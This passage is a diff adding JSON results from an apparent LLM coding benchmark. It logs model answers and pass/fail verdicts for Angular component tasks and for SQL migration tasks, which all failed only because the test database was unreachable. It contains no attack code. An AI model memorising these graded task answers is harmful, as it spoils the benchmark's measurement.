+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "05-ticker-component",
+          "passed": true,
+          "elapsed_s": 4.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-ticker-component",
+            "category": "ts-angular",
+            "file_name": "ticker.component.ts",
+            "spec_name": "ticker.component.spec.ts",
+            "response_length": 952,
+            "response_excerpt": "```ts\nimport { Component, OnDestroy, OnInit, signal } from '@angular/core';\nimport { Subscription, interval } from 'rxjs';\n\n/**\n * Displays a tick counter that increments once per second while the\n * component is alive. The subscription to the ticking interval MUST be\n * torn down when the component is destroyed -- otherwise the interval\n * keeps firing and updating state forever, leaking memory/CPU for every\n * instance ever created (a very common Angular component bug).\n */\n@Component({\n  selector: 'app-ticker',\n  standalone: true,\n  template: `<span>{{ count() }}</span>`,\n})\nexport class TickerComponent implements OnInit, OnDestroy {\n  readonly count = signal(0);\n\n  private subscription?: Subscription;\n\n  ngOnInit(): void {\n    this.subscription = interval(1000).subscribe(() => {\n      this.count.update((c) => c + 1);\n    });\n  }\n\n  ngOnDestroy(): void {\n    this.subscription?.unsubscribe();\n    this.subscription = undefined;\n  }\n}\n```",
+            "candidate_ts": "import { Component, OnDestroy, OnInit, signal } from '@angular/core';\nimport { Subscription, interval } from 'rxjs';\n\n/**\n * Displays a tick counter that increments once per second while the\n * component is alive. The subscription to the ticking interval MUST be\n * torn down when the component is destroyed -- otherwise the interval\n * keeps firing and updating state forever, leaking memory/CPU for every\n * instance ever created (a very common Angular component bug).\n */\n@Component({\n  selector: 'app-ticker',\n  standalone: true,\n  template: `<span>{{ count() }}</span>`,\n})\nexport class TickerComponent implements OnInit, OnDestroy {\n  readonly count = signal(0);\n\n  private subscription?: Subscription;\n\n  ngOnInit(): void {\n    this.subscription = interval(1000).subscribe(() => {\n      this.count.update((c) => c + 1);\n    });\n  }\n\n  ngOnDestroy(): void {\n    this.subscription?.unsubscribe();\n    this.subscription = undefined;\n  }\n}\n",
+            "candidate_length": 943,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/ticker.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "06-todo-list-component",
+          "passed": true,
+          "elapsed_s": 4.6,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-todo-list-component",
+            "category": "ts-angular",
+            "file_name": "todo-list.component.ts",
+            "spec_name": "todo-list.component.spec.ts",
+            "response_length": 1387,
+            "response_excerpt": "```ts\nimport { ChangeDetectionStrategy, Component, EventEmitter, Input, Output } from '@angular/core';\n\nexport interface Todo {\n  id: number;\n  text: string;\n  done: boolean;\n}\n\n/**\n * An OnPush component that displays a list of todos and lets the parent\n * toggle one via `toggle`. Because it runs OnPush, Angular only checks\n * this component for changes when one of its @Input() REFERENCES changes\n * (or a signal/event fires) -- mutating the existing array/object in\n * place is not enough to trigger a re-render from a parent's perspective,\n * and (worse here) corrupts the parent's original array unexpectedly.\n *\n * Therefore toggling produces a brand new array (with a new object for the\n * toggled todo) and emits that new reference, leaving the input untouched.\n */\n@Component({\n  selector: 'app-todo-list',\n  standalone: true,\n  changeDetection: ChangeDetectionStrategy.OnPush,\n  template: `\n    @for (todo of todos; track todo.id) {\n      <label>\n        <input type=\"checkbox\" [checked]=\"todo.done\" (change)=\"onToggle(todo.id)\" />\n        {{ todo.text }}\n      </label>\n    }\n  `,\n})\nexport class TodoListComponent {\n  @Input() todos: Todo[] = [];\n  @Output() toggle = new EventEmitter<Todo[]>();\n\n  onToggle(id: number): void {\n    const next = this.todos.map((t) => (t.id === id ? { ...t, done: !t.done } : t));\n    this.todos = next;\n    this.toggle.emit(next);\n  }\n}\n```",
+            "candidate_ts": "import { ChangeDetectionStrategy, Component, EventEmitter, Input, Output } from '@angular/core';\n\nexport interface Todo {\n  id: number;\n  text: string;\n  done: boolean;\n}\n\n/**\n * An OnPush component that displays a list of todos and lets the parent\n * toggle one via `toggle`. Because it runs OnPush, Angular only checks\n * this component for changes when one of its @Input() REFERENCES changes\n * (or a signal/event fires) -- mutating the existing array/object in\n * place is not enough to trigger a re-render from a parent's perspective,\n * and (worse here) corrupts the parent's original array unexpectedly.\n *\n * Therefore toggling produces a brand new array (with a new object for the\n * toggled todo) and emits that new reference, leaving the input untouched.\n */\n@Component({\n  selector: 'app-todo-list',\n  standalone: true,\n  changeDetection: ChangeDetectionStrategy.OnPush,\n  template: `\n    @for (todo of todos; track todo.id) {\n      <label>\n        <input type=\"checkbox\" [checked]=\"todo.done\" (change)=\"onToggle(todo.id)\" />\n        {{ todo.text }}\n      </label>\n    }\n  `,\n})\nexport class TodoListComponent {\n  @Input() todos: Todo[] = [];\n  @Output() toggle = new EventEmitter<Todo[]>();\n\n  onToggle(id: number): void {\n    const next = this.todos.map((t) => (t.id === id ? { ...t, done: !t.done } : t));\n    this.todos = next;\n    this.toggle.emit(next);\n  }\n}\n",
+            "candidate_length": 1378,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/todo-list.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "07-counter-display-component",
+          "passed": true,
+          "elapsed_s": 3.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-counter-display-component",
+            "category": "ts-angular",
+            "file_name": "counter-display.component.ts",
+            "spec_name": "counter-display.component.spec.ts",
+            "response_length": 611,
+            "response_excerpt": "```ts\nimport { Component } from '@angular/core';\nimport { CounterService } from './counter.service';\n\n/**\n * Displays and increments the shared app-wide counter. Every instance of\n * this component (e.g. two siblings on the same page) must read/write the\n * SAME underlying counter, since CounterService is `providedIn: 'root'`.\n */\n@Component({\n  selector: 'app-counter-display',\n  standalone: true,\n  template: `\n    <button (click)=\"counter.increment()\">+1</button>\n    <span>{{ counter.count() }}</span>\n  `,\n})\nexport class CounterDisplayComponent {\n  constructor(readonly counter: CounterService) {}\n}\n```",
+            "candidate_ts": "import { Component } from '@angular/core';\nimport { CounterService } from './counter.service';\n\n/**\n * Displays and increments the shared app-wide counter. Every instance of\n * this component (e.g. two siblings on the same page) must read/write the\n * SAME underlying counter, since CounterService is `providedIn: 'root'`.\n */\n@Component({\n  selector: 'app-counter-display',\n  standalone: true,\n  template: `\n    <button (click)=\"counter.increment()\">+1</button>\n    <span>{{ counter.count() }}</span>\n  `,\n})\nexport class CounterDisplayComponent {\n  constructor(readonly counter: CounterService) {}\n}\n",
+            "candidate_length": 602,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/counter-display.component.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        },
+        {
+          "id": "08-batch-processor",
+          "passed": true,
+          "elapsed_s": 3.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-batch-processor",
+            "category": "ts-angular",
+            "file_name": "batch-processor.ts",
+            "spec_name": "batch-processor.spec.ts",
+            "response_length": 594,
+            "response_excerpt": "```ts\n/**\n * Processes a list of items one at a time by calling an async\n * `processOne` function for each, collecting all results in the same\n * order as the input. If any item fails, the whole batch should fail\n * (reject) with that error -- partial/incomplete results must never be\n * returned as if the batch succeeded.\n */\nexport async function processBatch<T, R>(\n  items: T[],\n  processOne: (item: T) => Promise<R>,\n): Promise<R[]> {\n  const results: R[] = [];\n  for (const item of items) {\n    const result = await processOne(item);\n    results.push(result);\n  }\n  return results;\n}\n```",
+            "candidate_ts": "/**\n * Processes a list of items one at a time by calling an async\n * `processOne` function for each, collecting all results in the same\n * order as the input. If any item fails, the whole batch should fail\n * (reject) with that error -- partial/incomplete results must never be\n * returned as if the batch succeeded.\n */\nexport async function processBatch<T, R>(\n  items: T[],\n  processOne: (item: T) => Promise<R>,\n): Promise<R[]> {\n  const results: R[] = [];\n  for (const item of items) {\n    const result = await processOne(item);\n    results.push(result);\n  }\n  return results;\n}\n",
+            "candidate_length": 585,
+            "verifier": {
+              "command": [
+                "npx",
+                "ng",
+                "test",
+                "--include=src/app/bugs/batch-processor.spec.ts",
+                "--watch=false"
+              ],
+              "returncode": 0
+            }
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "sql-migrations",
+      "n_pass": 0,
+      "n_total": 6,
+      "wall_s": 20.2162082195282,
+      "returncode": 1,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-add-column-not-null",
+          "passed": false,
+          "elapsed_s": 1.6,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null =="
+          ],
+          "artifact": {
+            "task_id": "01-add-column-not-null",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null",
+            "response_length": 787,
+            "response_excerpt": "```sql\n-- Add shipping_status with a default so existing rows are backfilled\n-- (a NOT NULL column without a default cannot be added to a non-empty table).\nALTER TABLE orders\n    ADD COLUMN IF NOT EXISTS shipping_status TEXT NOT NULL DEFAULT 'pending';\n\n-- Keep the default in place for future rows, and constrain allowed values.\nALTER TABLE orders\n    ALTER COLUMN shipping_status SET DEFAULT 'pending';\n\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1\n        FROM pg_constraint\n        WHERE conname = 'orders_shipping_status_check'\n          AND conrelid = 'orders'::regclass\n    ) THEN\n        ALTER TABLE orders\n            ADD CONSTRAINT orders_shipping_status_check\n            CHECK (shipping_status IN ('pending', 'shipped', 'delivered', 'cancelled'));\n    END IF;\nEND\n$$;\n```",
+            "candidate_sql": "-- Add shipping_status with a default so existing rows are backfilled\n-- (a NOT NULL column without a default cannot be added to a non-empty table).\nALTER TABLE orders\n    ADD COLUMN IF NOT EXISTS shipping_status TEXT NOT NULL DEFAULT 'pending';\n\n-- Keep the default in place for future rows, and constrain allowed values.\nALTER TABLE orders\n    ALTER COLUMN shipping_status SET DEFAULT 'pending';\n\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1\n        FROM pg_constraint\n        WHERE conname = 'orders_shipping_status_check'\n          AND conrelid = 'orders'::regclass\n    ) THEN\n        ALTER TABLE orders\n            ADD CONSTRAINT orders_shipping_status_check\n            CHECK (shipping_status IN ('pending', 'shipped', 'delivered', 'cancelled'));\n    END IF;\nEND\n$$;\n",
+            "candidate_length": 777,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/01-add-column-not-null ==\n== Migration file: up.candidate.sql ==\nFAIL: could not create scratch database\npsql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused\n\tIs the server running on that host and accepting TCP/IP connections?"
+            }
+          }
+        },
+        {
+          "id": "02-unique-constraint-dupes",
+          "passed": false,
+          "elapsed_s": 5.1,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes =="
+          ],
+          "artifact": {
+            "task_id": "02-unique-constraint-dupes",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes",
+            "response_length": 1348,
+            "response_excerpt": "```sql\n-- Migration: enforce uniqueness on users.email\n--\n-- The existing data contains duplicate email addresses (e.g. rows 1 and 3),\n-- so adding the UNIQUE constraint directly would fail.  Instead of deleting\n-- rows (data loss), we keep the oldest row (lowest id) for each email exactly\n-- as-is and deterministically re-address the later duplicates so that no\n-- information is thrown away and every row still ends up with a unique value.\n\nWITH ranked AS (\n    SELECT\n        id,\n        email,\n        row_number() OVER (PARTITION BY email ORDER BY id) AS rn\n    FROM users\n)\nUPDATE users AS u\nSET email = CASE\n                WHEN position('@' IN r.email) > 0\n                    THEN left(r.email, position('@' IN r.email) - 1)\n                         || '+' || r.id::text\n                         || '@'\n                         || substring(r.email FROM position('@' IN r.email) + 1)\n                ELSE r.email || '+' || r.id::text\n            END\nFROM ranked AS r\nWHERE u.id = r.id\n  AND r.rn > 1;\n\n-- Add the constraint, guarded so the migration is safe to re-run.\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1\n        FROM pg_constraint\n        WHERE conrelid = 'users'::regclass\n          AND conname = 'users_email_key'\n    ) THEN\n        ALTER TABLE users ADD CONSTRAINT users_email_key UNIQUE (email);\n    END IF;\nEND\n$$;\n```",
+            "candidate_sql": "-- Migration: enforce uniqueness on users.email\n--\n-- The existing data contains duplicate email addresses (e.g. rows 1 and 3),\n-- so adding the UNIQUE constraint directly would fail.  Instead of deleting\n-- rows (data loss), we keep the oldest row (lowest id) for each email exactly\n-- as-is and deterministically re-address the later duplicates so that no\n-- information is thrown away and every row still ends up with a unique value.\n\nWITH ranked AS (\n    SELECT\n        id,\n        email,\n        row_number() OVER (PARTITION BY email ORDER BY id) AS rn\n    FROM users\n)\nUPDATE users AS u\nSET email = CASE\n                WHEN position('@' IN r.email) > 0\n                    THEN left(r.email, position('@' IN r.email) - 1)\n                         || '+' || r.id::text\n                         || '@'\n                         || substring(r.email FROM position('@' IN r.email) + 1)\n                ELSE r.email || '+' || r.id::text\n            END\nFROM ranked AS r\nWHERE u.id = r.id\n  AND r.rn > 1;\n\n-- Add the constraint, guarded so the migration is safe to re-run.\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1\n        FROM pg_constraint\n        WHERE conrelid = 'users'::regclass\n          AND conname = 'users_email_key'\n    ) THEN\n        ALTER TABLE users ADD CONSTRAINT users_email_key UNIQUE (email);\n    END IF;\nEND\n$$;\n",
+            "candidate_length": 1338,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/02-unique-constraint-dupes ==\n== Migration file: up.candidate.sql ==\nFAIL: could not create scratch database\npsql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused\n\tIs the server running on that host and accepting TCP/IP connections?"
+            }
+          }
+        },
+        {
+          "id": "03-rename-column-view",
+          "passed": false,
+          "elapsed_s": 4.3,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view =="
+          ],
+          "artifact": {
+            "task_id": "03-rename-column-view",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view",
+            "response_length": 1920,
+            "response_excerpt": "```sql\nBEGIN;\n\n-- The view low_stock_products depends on products.qty, so it must be removed\n-- before the column can be renamed/dropped (otherwise the migration fails).\nDROP VIEW IF EXISTS low_stock_products;\n\n-- Rename instead of DROP + ADD so existing quantities are preserved (no data loss).\nDO $$\nBEGIN\n    IF EXISTS (\n        SELECT 1 FROM information_schema.columns\n        WHERE table_schema = 'public' AND table_name = 'products' AND column_name = 'qty'\n    ) AND NOT EXISTS (\n        SELECT 1 FROM information_schema.columns\n        WHERE table_schema = 'public' AND table_name = 'products' AND column_name = 'quantity_in_stock'\n    ) THEN\n        ALTER TABLE products RENAME COLUMN qty TO quantity_in_stock;\n    END IF;\nEND\n$$;\n\n-- Ensure the column exists (e.g. if it was already added by a previous partial run).\nALTER TABLE products ADD COLUMN IF NOT EXISTS quantity_in_stock INTEGER NOT NULL DEFAULT 0;\n\n-- Backfill any rows that ended up NULL (defensive; column is NOT NULL DEFAULT 0).\nUPDATE products SET quantity_in_stock = 0 WHERE quantity_in_stock IS NULL;\n\nALTER TABLE products ALTER COLUMN quantity_in_stock SET DEFAULT 0;\nALTER TABLE products ALTER COLUMN quantity_in_stock SET NOT NULL;\n\n-- Guard against negative stock for future rows (idempotent).\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1 FROM pg_constraint\n        WHERE conrelid = 'products'::regclass AND conname = 'products_quantity_in_stock_nonnegative'\n    ) THEN\n        ALTER TABLE products\n            ADD CONSTRAINT products_quantity_in_stock_nonnegative\n            CHECK (quantity_in_stock >= 0) NOT VALID;\n        ALTER TABLE products\n            VALIDATE CONSTRAINT products_quantity_in_stock_nonnegative;\n    END IF;\nEND\n$$;\n\n-- Recreate the view on top of the renamed column.\nCREATE VIEW low_stock_products AS\n    SELECT id, name, quantity_in_stock AS qty\n    FROM products\n    WHERE quantity_in_stock < 10;\n\nCOMMIT;\n```",
+            "candidate_sql": "BEGIN;\n\n-- The view low_stock_products depends on products.qty, so it must be removed\n-- before the column can be renamed/dropped (otherwise the migration fails).\nDROP VIEW IF EXISTS low_stock_products;\n\n-- Rename instead of DROP + ADD so existing quantities are preserved (no data loss).\nDO $$\nBEGIN\n    IF EXISTS (\n        SELECT 1 FROM information_schema.columns\n        WHERE table_schema = 'public' AND table_name = 'products' AND column_name = 'qty'\n    ) AND NOT EXISTS (\n        SELECT 1 FROM information_schema.columns\n        WHERE table_schema = 'public' AND table_name = 'products' AND column_name = 'quantity_in_stock'\n    ) THEN\n        ALTER TABLE products RENAME COLUMN qty TO quantity_in_stock;\n    END IF;\nEND\n$$;\n\n-- Ensure the column exists (e.g. if it was already added by a previous partial run).\nALTER TABLE products ADD COLUMN IF NOT EXISTS quantity_in_stock INTEGER NOT NULL DEFAULT 0;\n\n-- Backfill any rows that ended up NULL (defensive; column is NOT NULL DEFAULT 0).\nUPDATE products SET quantity_in_stock = 0 WHERE quantity_in_stock IS NULL;\n\nALTER TABLE products ALTER COLUMN quantity_in_stock SET DEFAULT 0;\nALTER TABLE products ALTER COLUMN quantity_in_stock SET NOT NULL;\n\n-- Guard against negative stock for future rows (idempotent).\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1 FROM pg_constraint\n        WHERE conrelid = 'products'::regclass AND conname = 'products_quantity_in_stock_nonnegative'\n    ) THEN\n        ALTER TABLE products\n            ADD CONSTRAINT products_quantity_in_stock_nonnegative\n            CHECK (quantity_in_stock >= 0) NOT VALID;\n        ALTER TABLE products\n            VALIDATE CONSTRAINT products_quantity_in_stock_nonnegative;\n    END IF;\nEND\n$$;\n\n-- Recreate the view on top of the renamed column.\nCREATE VIEW low_stock_products AS\n    SELECT id, name, quantity_in_stock AS qty\n    FROM products\n    WHERE quantity_in_stock < 10;\n\nCOMMIT;\n",
+            "candidate_length": 1910,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/03-rename-column-view ==\n== Migration file: up.candidate.sql ==\nFAIL: could not create scratch database\npsql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused\n\tIs the server running on that host and accepting TCP/IP connections?"
+            }
+          }
+        },
+        {
+          "id": "04-non-idempotent-migration",
+          "passed": false,
+          "elapsed_s": 2.7,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration =="
+          ],
+          "artifact": {
+            "task_id": "04-non-idempotent-migration",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration",
+            "response_length": 893,
+            "response_excerpt": "```sql\n-- Add is_active flag (idempotent, backfills existing rows via DEFAULT)\nALTER TABLE accounts\n    ADD COLUMN IF NOT EXISTS is_active BOOLEAN NOT NULL DEFAULT true;\n\nCREATE INDEX IF NOT EXISTS idx_accounts_is_active ON accounts (is_active);\n\n-- Tier lookup table (idempotent)\nCREATE TABLE IF NOT EXISTS account_tiers (\n    name TEXT PRIMARY KEY\n);\n\nINSERT INTO account_tiers (name) VALUES ('free'), ('pro'), ('enterprise')\nON CONFLICT (name) DO NOTHING;\n\n-- Link accounts to a tier, defaulting existing rows to 'free'\nALTER TABLE accounts\n    ADD COLUMN IF NOT EXISTS tier TEXT NOT NULL DEFAULT 'free';\n\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1 FROM pg_constraint WHERE conname = 'account_tiers_name_fk'\n    ) THEN\n        ALTER TABLE accounts\n            ADD CONSTRAINT account_tiers_name_fk\n            FOREIGN KEY (tier) REFERENCES account_tiers (name);\n    END IF;\nEND\n$$;\n```",
+            "candidate_sql": "-- Add is_active flag (idempotent, backfills existing rows via DEFAULT)\nALTER TABLE accounts\n    ADD COLUMN IF NOT EXISTS is_active BOOLEAN NOT NULL DEFAULT true;\n\nCREATE INDEX IF NOT EXISTS idx_accounts_is_active ON accounts (is_active);\n\n-- Tier lookup table (idempotent)\nCREATE TABLE IF NOT EXISTS account_tiers (\n    name TEXT PRIMARY KEY\n);\n\nINSERT INTO account_tiers (name) VALUES ('free'), ('pro'), ('enterprise')\nON CONFLICT (name) DO NOTHING;\n\n-- Link accounts to a tier, defaulting existing rows to 'free'\nALTER TABLE accounts\n    ADD COLUMN IF NOT EXISTS tier TEXT NOT NULL DEFAULT 'free';\n\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1 FROM pg_constraint WHERE conname = 'account_tiers_name_fk'\n    ) THEN\n        ALTER TABLE accounts\n            ADD CONSTRAINT account_tiers_name_fk\n            FOREIGN KEY (tier) REFERENCES account_tiers (name);\n    END IF;\nEND\n$$;\n",
+            "candidate_length": 883,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/04-non-idempotent-migration ==\n== Migration file: up.candidate.sql ==\nFAIL: could not create scratch database\npsql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused\n\tIs the server running on that host and accepting TCP/IP connections?"
+            }
+          }
+        },
+        {
+          "id": "05-fk-missing-unique-target",
+          "passed": false,
+          "elapsed_s": 4.5,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target =="
+          ],
+          "artifact": {
+            "task_id": "05-fk-missing-unique-target",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target",
+            "response_length": 1343,
+            "response_excerpt": "```sql\n-- Add the new column (idempotent)\nALTER TABLE shipments\n    ADD COLUMN IF NOT EXISTS warehouse_code TEXT;\n\n-- warehouses.code is intended to be a unique business code, but nothing\n-- enforces that today. A foreign key can only reference a column that is\n-- backed by a unique/PK constraint, so create one first.\n-- (No rows are deleted: if duplicate codes ever exist, this fails loudly\n-- instead of silently destroying data.)\nCREATE UNIQUE INDEX IF NOT EXISTS warehouses_code_key\n    ON warehouses (code);\n\n-- Backfill existing shipment rows where a warehouse can be determined.\n-- shipments has no rows yet, so this is a no-op today, but it keeps the\n-- intent explicit and is safe to re-run.\nUPDATE shipments s\nSET warehouse_code = w.code\nFROM warehouses w\nWHERE s.warehouse_code IS NULL\n  AND w.code = s.warehouse_code;\n\n-- Add the foreign key only if it does not already exist (idempotent)\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1\n        FROM pg_constraint\n        WHERE conrelid = 'shipments'::regclass\n          AND conname = 'fk_shipments_warehouse_code'\n    ) THEN\n        ALTER TABLE shipments\n            ADD CONSTRAINT fk_shipments_warehouse_code\n            FOREIGN KEY (warehouse_code)\n            REFERENCES warehouses (code)\n            ON UPDATE CASCADE\n            ON DELETE RESTRICT;\n    END IF;\nEND\n$$;\n```",
+            "candidate_sql": "-- Add the new column (idempotent)\nALTER TABLE shipments\n    ADD COLUMN IF NOT EXISTS warehouse_code TEXT;\n\n-- warehouses.code is intended to be a unique business code, but nothing\n-- enforces that today. A foreign key can only reference a column that is\n-- backed by a unique/PK constraint, so create one first.\n-- (No rows are deleted: if duplicate codes ever exist, this fails loudly\n-- instead of silently destroying data.)\nCREATE UNIQUE INDEX IF NOT EXISTS warehouses_code_key\n    ON warehouses (code);\n\n-- Backfill existing shipment rows where a warehouse can be determined.\n-- shipments has no rows yet, so this is a no-op today, but it keeps the\n-- intent explicit and is safe to re-run.\nUPDATE shipments s\nSET warehouse_code = w.code\nFROM warehouses w\nWHERE s.warehouse_code IS NULL\n  AND w.code = s.warehouse_code;\n\n-- Add the foreign key only if it does not already exist (idempotent)\nDO $$\nBEGIN\n    IF NOT EXISTS (\n        SELECT 1\n        FROM pg_constraint\n        WHERE conrelid = 'shipments'::regclass\n          AND conname = 'fk_shipments_warehouse_code'\n    ) THEN\n        ALTER TABLE shipments\n            ADD CONSTRAINT fk_shipments_warehouse_code\n            FOREIGN KEY (warehouse_code)\n            REFERENCES warehouses (code)\n            ON UPDATE CASCADE\n            ON DELETE RESTRICT;\n    END IF;\nEND\n$$;\n",
+            "candidate_length": 1333,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target ==\n== Migration file: up.candidate.sql ==\nFAIL: could not create scratch database\npsql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused\n\tIs the server running on that host and accepting TCP/IP connections?"
+            }
+          }
+        },
+        {
+          "id": "06-bad-backfill-update",
+          "passed": false,
+          "elapsed_s": 1.9,
+          "reasons": [
+            "verify.sh failed (exit 1):",
+            "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update =="
+          ],
+          "artifact": {
+            "task_id": "06-bad-backfill-update",
+            "category": "sql-migrations",
+            "task_dir": "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update",
+            "response_length": 589,
+            "response_excerpt": "```sql\n-- Backfill orders.discount_percent from the referenced discount code.\n-- The original statement was missing the join condition, which produced a\n-- cross join and assigned an arbitrary (last-read) percent to every order.\n\nUPDATE orders AS o\nSET discount_percent = d.percent\nFROM discount_codes AS d\nWHERE o.discount_code = d.code\n  AND o.discount_percent IS DISTINCT FROM d.percent;\n\n-- Orders with no discount code should have 0 percent (matches the column default).\nUPDATE orders\nSET discount_percent = 0\nWHERE discount_code IS NULL\n  AND discount_percent IS DISTINCT FROM 0;\n```",
+            "candidate_sql": "-- Backfill orders.discount_percent from the referenced discount code.\n-- The original statement was missing the join condition, which produced a\n-- cross join and assigned an arbitrary (last-read) percent to every order.\n\nUPDATE orders AS o\nSET discount_percent = d.percent\nFROM discount_codes AS d\nWHERE o.discount_code = d.code\n  AND o.discount_percent IS DISTINCT FROM d.percent;\n\n-- Orders with no discount code should have 0 percent (matches the column default).\nUPDATE orders\nSET discount_percent = 0\nWHERE discount_code IS NULL\n  AND discount_percent IS DISTINCT FROM 0;\n",
+            "candidate_length": 579,
+            "verifier": {
+              "command": [
+                "bash",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/verify.sh",
+                "/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update",
+                "up.candidate.sql"
+              ],
+              "returncode": 1,
+              "output_tail": "== Task: /home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/06-bad-backfill-update ==\n== Migration file: up.candidate.sql ==\nFAIL: could not create scratch database\npsql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused\n\tIs the server running on that host and accepting TCP/IP connections?"
+            }
+          }
+        }
+      ],
+      "artifact_count": 6,
+      "logs": [
+        "== Migration file: up.candidate.sql ==",
+        "FAIL: could not create scratch database",
+        "psql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused",
+        "\tIs the server running on that host and accepting TCP/IP connections?",
+        "== Migration file: up.candidate.sql ==",
+        "FAIL: could not create scratch database",
+        "psql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused",
+        "\tIs the server running on that host and accepting TCP/IP connections?",
+        "== Migration file: up.candidate.sql ==",
+        "FAIL: could not create scratch database",
+        "psql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused",
+        "\tIs the server running on that host and accepting TCP/IP connections?",
+        "== Migration file: up.candidate.sql ==",
+        "FAIL: could not create scratch database",
+        "psql: error: connection to server at \"127.0.0.1\", port 15432 failed: Connection refused",
